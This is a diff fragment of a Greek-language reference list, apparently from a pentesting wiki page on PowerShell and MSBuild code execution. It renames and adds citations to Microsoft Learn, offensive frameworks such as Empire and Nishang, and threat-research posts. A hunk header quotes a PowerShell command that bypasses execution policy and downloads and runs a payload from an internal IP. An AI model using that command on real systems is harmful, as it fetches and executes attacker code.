+- [17] [Επιλογές μεταγλωττιστή – κανόνες χαρακτηριστικών γλώσσας (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/language)
 - [18] [Επιλογές μεταγλωττιστή – επιλογές εξόδου (Microsoft Learn)](https://learn.microsoft.com/en-us/dotnet/csharp/language-reference/compiler-options/output)
 - [19] [Nishang](https://github.com/samratashok/nishang)
 - [20] [Invoke-WebRequest (Microsoft Learn)](https://learn.microsoft.com/en-us/powershell/module/Microsoft.PowerShell.Utility/Invoke-WebRequest?view=powershell-5.1)
@@ -582,8 +608,11 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 - [23] [Empire (αρχειοθετημένο αποθετήριο)](https://github.com/EmpireProject/Empire)
 - [24] [Unicorn](https://github.com/trustedsec/unicorn)
 - [25] [WinPwn](https://github.com/SecureThisShit/WinPwn)
-- [26] [Wiki του Empire](https://bc-security.gitbook.io/empire-wiki/)
+- [26] [Empire Wiki](https://bc-security.gitbook.io/empire-wiki/)
 - [27] [multi_generate_agent | Wiki του Empire](https://bc-security.gitbook.io/empire-wiki/stagers/multi_generate_agent)
-- [28] [Unit 42 - Η εκστρατεία Blinder Tunnel στοχεύει κρίσιμες υποδομές του Ιράκ](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [28] [Unit 42 - Η εκστρατεία Blinder Tunnel στοχεύει υποδομές του Ιράκ](https://unit42.paloaltonetworks.com/blinder-tunnel-targets-critical-infrastructure/)
+- [29] [Microsoft Learn - Στοιχείο UsingTask (MSBuild)](https://learn.microsoft.com/en-us/visualstudio/msbuild/usingtask-element-msbuild?view=visualstudio)
+- [30] [Microsoft Learn - Σύνταξη εργασιών για το MSBuild](https://learn.microsoft.com/en-us/visualstudio/msbuild/task-writing?view=visualstudio)
+- [31] [Netskope Threat Labs - Μέσα στη νέα αλυσίδα του PavinLoader](https://threatlabs.netskope.com/blog/2026/11/inside-pavinloader)
 
 {{#include ../../banners/hacktricks-training.md}}
